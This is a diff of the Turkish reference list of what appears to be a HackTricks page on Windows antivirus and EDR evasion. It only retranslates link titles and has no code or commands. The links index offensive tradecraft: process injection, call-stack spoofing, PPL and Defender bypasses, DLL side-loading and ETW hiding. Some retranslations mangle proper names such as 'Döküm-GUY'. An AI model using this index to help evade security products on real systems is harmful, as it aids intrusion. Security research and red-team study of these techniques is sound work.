+- [1] [Gelişmiş Kaçınma Teknikleri: Hassas Modül Stomping](https://medium.com/@toneillcodes/advanced-evasion-tradecraft-precision-module-stomping-b51feb0978fe)
 - [2] [toneillcodes/windows-process-injection](https://github.com/toneillcodes/windows-process-injection)
-- [3] [Crystal Kit – blog](https://rastamouse.me/crystal-kit/)
-- [4] [Crystal-Kit – GitHub](https://github.com/rasta-mouse/Crystal-Kit)
-- [5] [Elastic – Call stack’ler, malware için artık bedava geçiş yok](https://www.elastic.co/security-labs/call-stacks-no-more-free-passes-for-malware)
+- [3] [Kristal Kiti – blog](https://rastamouse.me/crystal-kit/)
+- [4] [Kristal Kiti – GitHub](https://github.com/rasta-mouse/Crystal-Kit)
+- [5] [Elastic – Çağrı yığınları: kötü amaçlı yazılımlara artık bedava geçiş yok](https://www.elastic.co/security-labs/call-stacks-no-more-free-passes-for-malware)
 - [6] [Crystal Palace – belgeler](https://tradecraftgarden.org/docs.html)
 - [7] [simplehook – örnek](https://tradecraftgarden.org/simplehook.html)
 - [8] [stackcutting – örnek](https://tradecraftgarden.org/stackcutting.html)
-- [9] [Draugr – call-stack spoofing PIC](https://github.com/NtDallas/Draugr)
-- [10] [Unit42 – DarkCloud Stealer için yeni enfeksiyon zinciri ve ConfuserEx tabanlı obfuscation](https://unit42.paloaltonetworks.com/new-darkcloud-stealer-infection-chain/)
-- [11] [Synacktiv – Zero trust’ınıza güvenmeli misiniz? Zscaler posture kontrollerini atlatma](https://www.synacktiv.com/en/publications/should-you-trust-your-zero-trust-bypassing-zscaler-posture-checks.html)
-- [12] [Check Point Research – ToolShell’den önce: Storm-2603’ün önceki ransomware operasyonlarını inceleme](https://research.checkpoint.com/2025/before-toolshell-exploring-storm-2603s-previous-ransomware-operations/)
-- [13] [Hexacorn – DLL ForwardSideLoading: Forwarded export’ları kötüye kullanma](https://www.hexacorn.com/blog/2025/08/19/dll-forwardsideloading/)
-- [14] [Windows 11 Forwarded Exports envanteri (apis_fwd.txt)](https://hexacorn.com/d/apis_fwd.txt)
-- [15] [Microsoft Learn – Dynamic-link library arama sırası](https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order)
-- [16] [Microsoft Learn – Süreç güvenliği ve erişim hakları](https://learn.microsoft.com/en-us/windows/win32/procthread/process-security-and-access-rights)
+- [9] [Draugr – çağrı yığını sahteciliği PIC](https://github.com/NtDallas/Draugr)
+- [10] [Unit42 – DarkCloud Stealer için yeni bulaşma zinciri ve ConfuserEx tabanlı gizleme](https://unit42.paloaltonetworks.com/new-darkcloud-stealer-infection-chain/)
+- [11] [Synacktiv – Sıfır güveninize güvenmeli misiniz? Zscaler duruş denetimlerini aşma](https://www.synacktiv.com/en/publications/should-you-trust-your-zero-trust-bypassing-zscaler-posture-checks.html)
+- [12] [Check Point Research – ToolShell'den Önce: Storm-2603'ün Önceki Fidye Yazılımı Operasyonlarını İnceleme](https://research.checkpoint.com/2025/before-toolshell-exploring-storm-2603s-previous-ransomware-operations/)
+- [13] [Hexacorn – DLL ForwardSideLoading: Yönlendirilen Dışa Aktarımların Kötüye Kullanılması](https://www.hexacorn.com/blog/2025/08/19/dll-forwardsideloading/)
+- [14] [Windows 11 Yönlendirilen Dışa Aktarımlar Envanteri (apis_fwd.txt)](https://hexacorn.com/d/apis_fwd.txt)
+- [15] [Microsoft Learn – Dinamik bağlantı kitaplığı arama sırası](https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order)
+- [16] [Microsoft Learn – İşlem güvenliği ve erişim hakları](https://learn.microsoft.com/en-us/windows/win32/procthread/process-security-and-access-rights)
 - [17] [Microsoft – EKU başvurusu (MS-PPSEC)](https://learn.microsoft.com/openspecs/windows_protocols/ms-ppsec/651a90f3-e1f5-4087-8503-40d804429a88)
-- [18] [Sysinternals – Process Monitor](https://learn.microsoft.com/sysinternals/downloads/procmon)
+- [18] [Sysinternals – İşlem İzleyicisi](https://learn.microsoft.com/sysinternals/downloads/procmon)
 - [19] [CreateProcessAsPPL başlatıcısı](https://github.com/2x7EQ13/CreateProcessAsPPL)
-- [20] [Zero Salarium – Protected Process Light (PPL) desteğiyle EDR’lara karşı koyma](https://www.zerosalarium.com/2025/08/countering-edrs-with-backing-of-ppl-protection.html)
-- [21] [Zero Salarium – Folder Redirect tekniğiyle Windows Defender’ın koruyucu kabuğunu kırma](https://www.zerosalarium.com/2025/09/Break-Protective-Shell-Windows-Defender-Folder-Redirect-Technique-Symlink.html)
+- [20] [Zero Salarium – EDR’lerle Korunan Süreç Işığının (PPL) Desteğiyle Mücadele](https://www.zerosalarium.com/2025/08/countering-edrs-with-backing-of-ppl-protection.html)
+- [21] [Zero Salarium – Klasör Yönlendirme Tekniğiyle Windows Defender’ın Koruyucu Kabuğunu Kırmak](https://www.zerosalarium.com/2025/09/Break-Protective-Shell-Windows-Defender-Folder-Redirect-Technique-Symlink.html)
 - [22] [Microsoft – mklink komut başvurusu](https://learn.microsoft.com/windows-server/administration/windows-commands/mklink)
-- [23] [Check Point Research – Saf perdenin ardında: RAT’ten builder’a, coder’a](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
-- [24] [Rapid7 – SantaStealer şehre geliyor: Yeni ve iddialı bir infostealer](https://www.rapid7.com/blog/post/tr-santastealer-is-coming-to-town-a-new-ambitious-infostealer-advertised-on-underground-forums)
-- [25] [ChromElevator – Chrome App Bound Encryption şifre çözme](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption)
-- [26] [Check Point Research – GachiLoader: API tracing ile Node.js malware’ini alt etme](https://research.checkpoint.com/2025/gachiloader-node-js-malware-with-api-tracing/)
-- [27] [Uyuyan Güzel: Crystal Palace ile Adaptix’i uyutma](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty/)
-- [28] [SensePost – Süreç parametresi zehirleme](https://sensepost.com/blog/2026/process-parameter-poisoning/)
-- [29] [Orange Cyberdefense – p3-loader](https://github.com/Orange-Cyberdefense/p3-loader)
-- [30] [Uyuyan Güzel II: CFG, CET ve stack spoofing](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty-ii)
-- [31] [Ekko uyku obfuscation’ı](https://github.com/Cracked5pider/Ekko)
+- [23] [Check Point Research – Saf Perdenin Ardında: RAT’ten Oluşturucuya, Oradan Kodlayıcıya](https://research.checkpoint.com/2025/under-the-pure-curtain-from-rat-to-builder-to-coder/)
+- [24] [Rapid7 – SantaStealer Şehre Geliyor: Yeni ve İddialı Bir Bilgi Hırsızı](https://www.rapid7.com/blog/post/tr-santastealer-is-coming-to-town-a-new-ambitious-infostealer-advertised-on-underground-forums)
+- [25] [ChromElevator – Chrome App Bound Şifrelemesinin Çözülmesi](https://github.com/xaitax/Chrome-App-Bound-Encryption-Decryption)
+- [26] [Check Point Research – GachiLoader: API İzlemeyle Node.js Kötü Amaçlı Yazılımlarını Etkisizleştirmek](https://research.checkpoint.com/2025/gachiloader-node-js-malware-with-api-tracing/)
+- [27] [Uyuyan Güzel: Crystal Palace ile Adaptix’i Uyutmak](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty/)
+- [28] [SensePost – Süreç Parametresi Zehirleme](https://sensepost.com/blog/2026/process-parameter-poisoning/)
+- [29] [Orange Siber Savunma – p3-loader](https://github.com/Orange-Cyberdefense/p3-loader)
+- [30] [Uyuyan Güzel II: CFG, CET ve Yığın Sahteciliği](https://maorsabag.github.io/posts/adaptix-stealthpalace/sleeping-beauty-ii)
+- [31] [Ekko uyku gizleme tekniği](https://github.com/Cracked5pider/Ekko)
 - [32] [SysWhispers4 – GitHub](https://github.com/JoasASantos/SysWhispers4)
-- [33] [blog.xpnsec.com - Dotnet ETW’nizi gizleme](https://blog.xpnsec.com/hiding-your-dotnet-etw)
+- [33] [blog.xpnsec.com - Dotnet ETW’nizi Gizleme](https://blog.xpnsec.com/hiding-your-dotnet-etw)
 - [34] [repnz/etw-providers-docs](https://github.com/repnz/etw-providers-docs)
-- [35] [trustedsec.com - Red Team operasyonlarında Chrome Remote Desktop’ı kötüye kullanma: Pratik bir rehber](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide)
-- [36] [Check Point Research - BTR Reforged: Defender’ın remediation driver’ını kernel operasyonu primitive’i olarak silahlandırma](https://research.checkpoint.com/2026/btr-reforged-weaponizing-defenders-remediation-driver-as-a-kernel-operation-primitive/)
-- [37] [Dump-GUY - BTR_CLI](https://github.com/Dump-GUY/BTR_CLI)
-- [38] [MDSec Function Peekaboo eşlikçi kodu](https://github.com/mdsecactivebreach/functionpeekaboo)
-- [39] [MDSec - Function Peekaboo: LLVM kullanarak kendini maskeleyen fonksiyonlar oluşturma](https://mdsec.co.uk/2025/10/function-peekaboo-crafting-self-masking-functions-using-llvm/)
-- [40] [Microsoft Learn - VirtualProtect](https://learn.microsoft.com/en-us/windows/win32/api/memoryapi/nf-memoryapi-virtualprotect)
+- [35] [trustedsec.com - Kırmızı Takım Operasyonlarında Chrome Remote Desktop’ı Kötüye Kullanma: Uygulamalı Bir Kılavuz](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide)
+- [36] [Check Point Research - BTR Reforged: Defender’ın Düzeltme Sürücüsünü Çekirdek İşlem İlkel Öğesi Olarak Silahlandırma](https://research.checkpoint.com/2026/btr-reforged-weaponizing-defenders-remediation-driver-as-a-kernel-operation-primitive/)
+- [37] [Döküm-GUY - BTR_CLI](https://github.com/Dump-GUY/BTR_CLI)
+- [38] [MDSec Function Peekaboo yardımcı kodu](https://github.com/mdsecactivebreach/functionpeekaboo)
+- [39] [MDSec - Function Peekaboo: LLVM Kullanarak Kendini Maskeleyen İşlevler Oluşturma](https://mdsec.co.uk/2025/10/function-peekaboo-crafting-self-masking-functions-using-llvm/)
+- [40] [Microsoft Öğrenimi - VirtualProtect](https://learn.microsoft.com/en-us/windows/win32/api/memoryapi/nf-memoryapi-virtualprotect)
 - [41] [TwoSevenOneT - InjectSetConsole kaynak kodu](https://github.com/TwoSevenOneT/InjectSetConsole)
-- [42] [Microsoft Learn - CreatePipe fonksiyonu](https://learn.microsoft.com/en-us/windows/win32/api/namedpipeapi/nf-namedpipeapi-createpipe)
-- [43] [Microsoft Learn - Yönlendirilmiş girdi ve çıktıyla bir child process oluşturma](https://learn.microsoft.com/en-us/windows/win32/procthread/creating-a-child-process-with-redirected-input-and-output)
-- [44] [Praetorian - GhostPack Necromancy: WasmForge ile C# araçlarını yeniden oluşturma](https://praetorian.com/blog/wasmforge-csharp-ghostpack-edr-evasion)
+- [42] [Microsoft Learn - CreatePipe işlevi](https://learn.microsoft.com/en-us/windows/win32/api/namedpipeapi/nf-namedpipeapi-createpipe)
+- [43] [Microsoft Learn - Yönlendirilmiş Girdi ve Çıktıyla Alt Süreç Oluşturma](https://learn.microsoft.com/en-us/windows/win32/procthread/creating-a-child-process-with-redirected-input-and-output)
+- [44] [Praetorian - GhostPack Necromancy: C# araçlarını WasmForge ile yeniden oluşturma](https://praetorian.com/blog/wasmforge-csharp-ghostpack-edr-evasion)
 - [45] [WasmForge - C# / .NET projelerini derleme](https://github.com/praetorian-inc/wasmforge/blob/main/docs/CSHARP.md)
-- [46] [DLLParty proof-of-concept ve kaynak kodu](https://github.com/epersic/DLLParty)
-- [47] [DLLParty — shellcodeless DLL injection için thread pool internals’ı kötüye kullanma](https://medium.com/@persic.eno/dllparty-abusing-thread-pool-internals-for-shellcodeless-dll-injection-7c84106f7745)
-- [48] [EMBER2024 benchmark veri kümesi ve thrember araçları](https://github.com/FutureComputing4AI/EMBER2024)
-- [49] [Red team implant’larını değerlendirmek için EMBER2024 kullanımı](https://mez0.cc/posts/evaluating-implants-with-ember/)
-- [50] [MSec Operations – Machine learning tabanlı tespitlerden kaçınma](https://msecops.de/blog/posts/ml-evasion/)
-- [51] [Kaspersky Securelist – NetamLoader XAML tabanlı .NET yükleme framework’ü](https://securelist.com/netamloader/121676)
-- [52] [Microsoft Learn – AMSI_RESULT enumeration](https://learn.microsoft.com/en-us/windows/win32/api/amsi/ne-amsi-amsi_result)
-- [53] [Microsoft Learn – IAntimalware::Scan metodu](https://learn.microsoft.com/en-us/windows/win32/api/amsi/nf-amsi-iantimalware-scan)
+- [46] [DLLParty kavram kanıtı ve kaynak kodu](https://github.com/epersic/DLLParty)
+- [47] [DLLParty — kabuk kodu gerektirmeyen DLL enjeksiyonu için iş parçacığı havuzu dahili bileşenlerinin kötüye kullanılması](https://medium.com/@persic.eno/dllparty-abusing-thread-pool-internals-for-shellcodeless-dll-injection-7c84106f7745)
+- [48] [EMBER2024 kıyaslama veri kümesi ve thrember araçları](https://github.com/FutureComputing4AI/EMBER2024)
+- [49] [Kırmızı takım implantlarını değerlendirmek için EMBER2024'ü kullanma](https://mez0.cc/posts/evaluating-implants-with-ember/)
+- [50] [MSec Operations – Makine öğrenimi tabanlı tespitlerden kaçınma](https://msecops.de/blog/posts/ml-evasion/)
+- [51] [Kaspersky Securelist – NetamLoader XAML tabanlı .NET yükleme çerçevesi](https://securelist.com/netamloader/121676)
+- [52] [Microsoft Learn – AMSI_RESULT numaralandırması](https://learn.microsoft.com/en-us/windows/win32/api/amsi/ne-amsi-amsi_result)
+- [53] [Microsoft Learn – IAntimalware::Scan yöntemi](https://learn.microsoft.com/en-us/windows/win32/api/amsi/nf-amsi-iantimalware-scan)
 - [54] [Zscaler ThreatLabz - 2CLoader teknik analizi](https://zscaler.com/blogs/security-research/2cloader-new-malware-loader-delivering-vidar-and-remus)
-- [55] [tprtdll-Injection genel bakış ve export envanteri](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/README.md)
-- [56] [Trusted-twin self-injection PoC](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_self.cpp)
-- [57] [Trusted-twin cross-process injection PoC](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_cross.cpp)
+- [55] [tprtdll enjeksiyonuna genel bakış ve dışa aktarma envanteri](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/README.md)
+- [56] [Trusted-twin kendi kendine enjeksiyon PoC'si](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_self.cpp)
+- [57] [Trusted-twin süreçler arası enjeksiyon PoC'si](https://github.com/ivancabrera02/tprtdll-Injection/blob/main/trustedtwin_cross.cpp)
 
 {{#include ../banners/hacktricks-training.md}}
